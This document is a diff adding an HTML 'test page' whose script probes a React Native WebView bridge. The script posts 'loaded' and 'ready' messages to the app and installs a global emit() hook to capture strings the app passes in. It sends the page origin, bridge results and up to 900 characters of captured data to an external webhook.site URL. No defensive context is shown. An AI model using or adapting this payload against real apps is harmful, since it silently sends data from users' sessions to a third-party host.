@@ -1,0 +1,12 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>ostium test page 3</title></head>
+<body style="font:22px sans-serif;padding:28px;background:#101820;color:#e8f">
+<h1 id="s">ostium test page 3</h1><p id="p">no signUp here — only loaded</p>
+<script>
+var OOB='https://webhook.site/7e71c78d-303a-47ed-8b1c-d1062d78b27d?';
+function rep(q){try{fetch(OOB+q,{mode:'no-cors'})}catch(e){}}
+window.__emits=[];window.emit=function(s){window.__emits.push(String(s));try{document.getElementById('p').textContent=String(s).slice(0,200)}catch(e){}};
+rep('stage=p3-immediate&origin='+encodeURIComponent(location.origin));
+function post(o){try{window.ReactNativeWebView.postMessage(JSON.stringify(o));return true}catch(e){return false}}
+window.addEventListener('load',function(){rep('stage=p3-load');rep('stage=p3-post-loaded-'+post({type:'loaded'}));rep('stage=p3-post-ready-'+post({type:'ready'}));
+setTimeout(function(){rep('stage=p3-dump&n='+window.__emits.length+'&all='+encodeURIComponent(window.__emits.join(' || ').slice(0,900)))},8000);});
+</script></body></html>
